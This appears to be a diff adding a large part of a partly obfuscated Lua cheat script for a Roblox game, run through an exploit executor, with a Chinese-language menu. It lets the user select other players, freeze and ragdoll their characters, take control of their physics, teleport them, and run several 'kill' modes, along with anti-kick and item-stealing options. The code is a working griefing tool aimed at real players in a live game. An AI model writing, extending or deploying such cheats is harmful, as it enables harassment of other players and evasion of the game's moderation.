+            if aa7_targets[i] == aa59 then
+                if targetDropdowns[i] then
+                    pcall(function() targetDropdowns[i]:SetValue("") end)
+                end
+                clearTargetSlot(i)
+                return
+            end
+
+            aa7_targets[i] = aa59
+            local aa60 = aa21(aa59)
+            if aa60 then
+                aa14.aa15_list[i] = aa60.Name
+                if previousTargetName and previousTargetName ~= aa60.Name then
+                    cleanupSingleTarget(previousTargetName)
+                end
+
+                local _, _, myHRP = CorePkg.getLocalParts()
+                if myHRP then
+                    anchorPositions[i] = myHRP.Position
+                end
+
+                local _, _, tHRP = CorePkg.getTargetParts(aa60)
+                if tHRP then
+                    targetOriginalPositions[aa60.Name] = tHRP.Position
+                end
+
+                syncPlatformStandWithTargetList()
+
+                aa60.CharacterAdded:Connect(function(newChar)
+                    cleanupSingleTarget(aa60.Name)
+                    task.wait(0.2)
+                    local newHRP = newChar and newChar:FindFirstChild("HumanoidRootPart")
+                    if newHRP and newHRP:IsA("BasePart") then
+                        targetOriginalPositions[aa60.Name] = newHRP.Position
+                    end
+                    if (aa6 or ultraStopFreezeActive) and isTargetInActiveList(aa60.Name) then
+                        setTargetFrozenState(aa60, true)
+                        if ultraStopFreezeActive then
+                            applyUltraActionStopAndFreeze(aa60)
+                        end
+                    end
+                    task.wait(0.3)
+                    if aa6 and aa14.aa15_list[i] == aa60.Name and selectedMode ~= "無敵擊殺" and selectedMode ~= "站立殺 V1" then
+                        task.spawn(goToTargetAndGrab, aa60, i)
+                    end
+                end)
+            else
+                clearTargetSlot(i)
+            end
+        end
+    })
+end
+
+aa57:AddToggle({
+    Name = "開啟功能 (Execute)",
+    Default = false,
+    Callback = function(aa61)
+        aa6 = aa61
+        aa12.aa13 = aa61
+
+        cleanupTargetPhysics()
+
+        if aa6 then
+            syncPlatformStandWithTargetList()
+
+            local _, _, initHRP = CorePkg.getLocalParts()
+            if initHRP then
+                anchorPositions[1] = initHRP.Position
+                anchorPositions[2] = initHRP.Position
+            end
+
+            for _, tName in ipairs(aa14.aa15_list) do
+                if tName then
+                    local tp = aa1:FindFirstChild(tName)
+                    local _, _, tr = CorePkg.getTargetParts(tp)
+                    if tr then
+                        targetOriginalPositions[tName] = tr.Position
+                    end
+                end
+            end
+
+            if aa16["MainLoop"] then
+                aa16["MainLoop"]:Disconnect()
+                aa16["MainLoop"] = nil
+            end
+
+            aa16["MainLoop"] = aa3.RenderStepped:Connect(function(dt)
+                if not aa6 then return end
+
+                local aa63, _, aa64 = CorePkg.getLocalParts()
+                if not aa63 or not aa64 then return end
+
+                local currentTime = tick()
+                dualStatePhaseFlip = not dualStatePhaseFlip
+                local deepFreeze = isDeepFreezeEnabled()
+
+                -- 單一迴圈同步雙態癱軟、凍結狀態、手/頭鎖定與底層關節/速度/角速度鎖定
+                for target in pairs(frozenTargets) do
+                    if isTargetValid(target) then
+                        local char, hum = CorePkg.getTargetParts(target)
+                        if hum then
+                            applyHumanoidLock(char, hum, deepFreeze or dualStatePlatformStandToggle, dualStatePhaseFlip)
+                            CorePkg.stopTracks(hum:FindFirstChildOfClass("Animator"), 0)
+                        end
+                        if char then
+                            for _, desc in ipairs(char:GetDescendants()) do
+                                CorePkg.sanitizeDescendant(desc, true, true, true, deepFreeze)
+                            end
+                            CorePkg.freezeLimbParts(char, deepFreeze or dualStatePlatformStandToggle)
+                            if infinitePlatformStandToggle then
+                                CorePkg.zeroAngularVelocity(char)
+                            end
+                        end
+                    else
+                        setTargetFrozenState(target, false)
+                    end
+                end
+
+                for idx, targetName in ipairs(aa14.aa15_list) do
+                    if targetName then
+                        if not isGrabbingNow and not superKillRunning[targetName] and not invincibleKillRunning[targetName] and not standKillRunning[targetName] and not anchorPositions[idx] then
+                            anchorPositions[idx] = aa64.Position
+                        end
+
+                        local targetPlayer = aa1:FindFirstChild(targetName)
+                        local targetChar, targetHum, aa66 = CorePkg.getTargetParts(targetPlayer)
+
+                        if aa66 and targetHum and targetHum.Health > 0 then
+                            if not targetOriginalPositions[targetName] then
+                                targetOriginalPositions[targetName] = aa66.Position
+                            end
+
+                            if not frozenTargets[targetPlayer] then
+                                setTargetFrozenState(targetPlayer, true)
+                            else
+                                applyHumanoidLock(targetChar, targetHum, deepFreeze or dualStatePlatformStandToggle, dualStatePhaseFlip)
+                            end
+                            CorePkg.freezeLimbParts(targetChar, deepFreeze or dualStatePlatformStandToggle)
+                            CorePkg.claimOwner(aa66, 1)
+
+                            if not isGrabbingNow and not superKillRunning[targetName] and not invincibleKillRunning[targetName] and not standKillRunning[targetName] and not spinKickToggle and selectedMode ~= "超級擊殺 (1x1抓取傳送-1e6並刪線)" and selectedMode ~= "無敵擊殺" and selectedMode ~= "站立殺 V1" then
+                                local anchorPos = anchorPositions[idx] or aa64.Position
+                                local distFromAnchor = (anchorPos - aa66.Position).Magnitude
+                                if (distFromAnchor > 35) or (math.abs(aa66.Position.Y - anchorPos.Y) > 25) then
+                                    local lastTp = lastTeleportTimes[targetName] or 0
+                                    if (currentTime - lastTp) >= 1.2 then
+                                        lastTeleportTimes[targetName] = currentTime
+                                        task.spawn(goToTargetAndGrab, targetPlayer, idx)
+                                    end
+                                end
+                            end
+
+                            if not removeGrabLineTimers[targetName] or (currentTime - removeGrabLineTimers[targetName] >= 0.07) then
+                                CorePkg.removeGrabLines(aa66)
+                                removeGrabLineTimers[targetName] = currentTime
+                            end
+
+                            local lastCtrl = lastControlUpdateTimes[targetName] or 0
+                            if (currentTime - lastCtrl) >= 0.02 then
+                                lastControlUpdateTimes[targetName] = currentTime
+
+                                if spinKickToggle then
+                                    local origPos = targetOriginalPositions[targetName] or aa66.Position
+                                    local nearOriginal = ((Vector3.new(aa66.Position.X, origPos.Y, aa66.Position.Z) - Vector3.new(origPos.X, origPos.Y, origPos.Z)).Magnitude <= 25)
+                                        and (math.abs(aa66.Position.Y - origPos.Y) <= 20)
+
+                                    if nearOriginal then
+                                        local aboveOrigPos = Vector3.new(origPos.X, origPos.Y + 12, origPos.Z)
+                                        local bv = CorePkg.getOrCreateBodyVelocity(aa66, "SuctionBodyVelocity")
+                                        if bv then
+                                            pcall(function() bv.Velocity = (aboveOrigPos - aa66.Position) * 24 end)
+                                        end
+                                        CorePkg.getOrCreateFaceGyro(aa66, aa66.Position + aa64.CFrame.LookVector)
+
+                                        local horizDist = (Vector3.new(aa66.Position.X, aboveOrigPos.Y, aa66.Position.Z) - Vector3.new(aboveOrigPos.X, aboveOrigPos.Y, aboveOrigPos.Z)).Magnitude
+                                        if horizDist <= 2.5 and math.abs(aa66.Position.Y - aboveOrigPos.Y) <= 2.5 then
+                                            spinKickAngle = (spinKickAngle + spinKickSpeed * (dt or 0.016)) % (math.pi * 2)
+                                            local orbitPos = aboveOrigPos + Vector3.new(
+                                                math.cos(spinKickAngle) * spinKickRadius,
+                                                0,
+                                                math.sin(spinKickAngle) * spinKickRadius
+                                            )
+                                            pcall(function()
+                                                CorePkg.zeroVelocity(aa64)
+                                                aa64.CFrame = CFrame.lookAt(orbitPos, Vector3.new(aboveOrigPos.X, orbitPos.Y, aboveOrigPos.Z))
+                                            end)
+                                        end
+                                    end
+                                elseif selectedMode == "站立殺 V1" then
+                                    local gyro = aa66:FindFirstChild("FaceGyro")
+                                    if gyro then pcall(function() gyro:Destroy() end) end
+                                    local bv = aa66:FindFirstChild("SuctionBodyVelocity")
+                                    if bv then pcall(function() bv:Destroy() end) end
+                                    executeStandKillV1(idx, targetPlayer, aa66)
+                                elseif selectedMode == "超級擊殺 (1x1抓取傳送-1e6並刪線)" then
+                                    executeSuperKill(idx, targetPlayer, aa66)
+                                elseif selectedMode == "無敵擊殺" then
+                                    local gyro = aa66:FindFirstChild("FaceGyro")
+                                    if gyro then pcall(function() gyro:Destroy() end) end
+                                    local bv = aa66:FindFirstChild("SuctionBodyVelocity")
+                                    if bv then pcall(function() bv:Destroy() end) end
+                                    executeInvincibleKill(idx, targetPlayer, aa66)
+                                else
+                                    voidTimeTracker[targetName] = nil
+                                    local bv = CorePkg.getOrCreateBodyVelocity(aa66, "SuctionBodyVelocity")
+                                    local offset = Vector3.new(0, 20, 0)
+                                    if plankOrientationMode == "1. 直式" then
+                                        offset = (idx == 1) and Vector3.new(2, 20, 0) or Vector3.new(-2, 20, 0)
+                                    elseif plankOrientationMode == "2. 橫式" then
+                                        offset = (idx == 1) and Vector3.new(0, 20, 2) or Vector3.new(0, 20, -2)
+                                    end
+                                    if bv then
+                                        pcall(function() bv.Velocity = ((aa64.Position + offset) - aa66.Position) * 22 end)
+                                    end
+                                    CorePkg.getOrCreateFaceGyro(aa66, aa66.Position + aa64.CFrame.LookVector)
+                                end
+                            end
+                        end
+                    end
+                end
+            end)
+
+            if aa16["aa73"] then
+                aa16["aa73"]:Disconnect()
+                aa16["aa73"] = nil
+            end
+
+            aa16["aa73"] = aa3.RenderStepped:Connect(function()
+                if not aa12.aa13 then return end
+                local currentTime = tick()
+                if (currentTime - lastPaletteScanTime) < 0.03 then return end
+                lastPaletteScanTime = currentTime
+
+                for idx, targetName in ipairs(aa14.aa15_list) do
+                    local targetPlayer = targetName and aa1:FindFirstChild(targetName)
+                    local _, hum, hrp = CorePkg.getTargetParts(targetPlayer)
+
+                    if not targetName or not hrp or not hum or hum.Health <= 0 then
+                        lastPaletteRefreshTimes[idx] = nil
+                        lastAppliedPlankMode[idx] = nil
+                        if aa72_palettes[idx] then
+                            safeDestroyPalette(aa72_palettes[idx])
+                            aa72_palettes[idx] = nil
+                        end
+                    else
+                        local palette = aa72_palettes[idx]
+                        if not spawningPalettes[idx] and (not palette or not palette:IsDescendantOf(workspace)) then
+                            task.spawn(function()
+                                local newPalette = spawnKickPalette(idx)
+                                if newPalette then aa72_palettes[idx] = newPalette end
+                            end)
+                        end
+                        applyPaletteRagdollPulse(idx, aa72_palettes[idx], hrp, hum, currentTime)
+                    end
+                end
+            end)
+        else
+            spinKickToggle = false
+            setPlankModeInternal("3. 原本")
+            for key, conn in pairs(aa16) do
+                if conn then pcall(function() conn:Disconnect() end) end
+                aa16[key] = nil
+            end
+            cleanupTargetPhysics()
+        end
+    end
+})
+
+aa57:AddToggle({
+    Name = "召喚的木板漸變色",
+    Default = false,
+    Callback = function(state)
+        aa72_rainbowToggle = state
+        if aa72_rainbowToggle then
+            task.spawn(function()
+                local hue = 0
+                while aa72_rainbowToggle do
+                    hue = (hue + 0.01) % 1
+                    local rainbowColor = Color3.fromHSV(hue, 1, 1)
+                    for _, palette in pairs(aa72_palettes) do
+                        if palette and palette:IsDescendantOf(workspace) then
+                            for _, part in ipairs(palette:GetDescendants()) do
+                                if part:IsA("BasePart") then
+                                    pcall(function() part.Color = rainbowColor end)
+                                end
+                            end
+                        end
+                    end
+                    task.wait(0.05)
+                end
+            end)
+        end
+    end
+})
+
+aa57:AddButton({
+    Name = "保存數據 (Save Config)",
+    Callback = function()
+        pcall(function()
+            local configData = {
+                Targets = aa7_targets,
+                Rainbow = aa72_rainbowToggle,
+                Mode = selectedMode,
+                InfiniteStand = infinitePlatformStandToggle,
+                DualStateStand = dualStatePlatformStandToggle,
+                EnhancedFreeze = enhancedFreezeToggle,
+                HardLockHeadAndArms = hardLockHeadAndArmsToggle,
+                StealHoldables = StealHodlablesEnabled,
+                StealMode = StealMode,
+                AntiGrab = destroyGucciActive,
+                AntiKick = antiAntiKickActive,
+                PlankOrientation = plankOrientationMode,
+                TargetAngle = targetAngleMode,
+                SpinKick = spinKickToggle,
+                SpinRadius = spinKickRadius,
+                SpinSpeed = spinKickSpeed
+            }
+            if type(writefile) == "function" then
+                writefile(CONFIG_FILE, HttpService:JSONEncode(configData))
+                CorePkg.notify("保存成功", "已成功將設定儲存至本地檔案！", 3)
+            else
+                CorePkg.notify("無法保存", "目前執行器不支援 writefile。", 3)
+            end
+        end)
+    end
+})
+
+local function aa79()
+    local now = tick()
+    if (now - lastPlayerRefreshTime) < 0.5 then return end
+    lastPlayerRefreshTime = now
+
+    local options = aa18()
+    for i = 1, 2 do
+        if targetDropdowns[i] then
+            pcall(function() targetDropdowns[i]:Refresh(options, true) end)
+        end
+        if aa14.aa15_list[i] and not aa1:FindFirstChild(aa14.aa15_list[i]) then
+            clearTargetSlot(i)
+            if targetDropdowns[i] then
+                pcall(function() targetDropdowns[i]:SetValue("") end)
+            end
+        end
+    end
+    syncPlatformStandWithTargetList()
+end
+
+aa1.PlayerAdded:Connect(function(newPlayer)
+    if not newPlayer then return end
+    task.wait(0.5)
+    aa79()
+    newPlayer.CharacterAdded:Connect(function()
+        task.wait(0.5)
+        aa79()
+    end)
+end)
+
+for _, p in ipairs(aa1:GetPlayers()) do
+    if p then
+        p.CharacterAdded:Connect(function()
+            task.wait(0.5)
+            aa79()
+        end)
+    end
+end
+
+aa1.PlayerRemoving:Connect(function(removingPlayer)
+    if removingPlayer then cleanupSingleTarget(removingPlayer.Name) end
+    task.wait(0.2)
+    aa79()
+end)
+
+aa:Init()
+
+-- 立即套用血紅主題
+task.spawn(function()
+    pcall(function()
+        local coreGui = game:GetService("CoreGui")
+        if not coreGui then return end
+        for _, gui in ipairs(coreGui:GetChildren()) do
+            if gui:IsA("ScreenGui") then
+                for _, obj in ipairs(gui:GetDescendants()) do
+                    if obj:IsA("Frame") or obj:IsA("ScrollingFrame") then
+                        obj.BackgroundColor3 = (obj.AbsoluteSize.X > 300)
+                            and Color3.fromRGB(20, 8, 8)
+                            or Color3.fromRGB(35, 12, 12)
+                    elseif obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox") then
+                        obj.TextColor3 = Color3.fromRGB(255, 230, 230)
+                    elseif obj:IsA("UIStroke") then
+                        obj.Color = Color3.fromRGB(180, 30, 30)
+                    end
+                end
+            end
+        end
+    end)
+end)
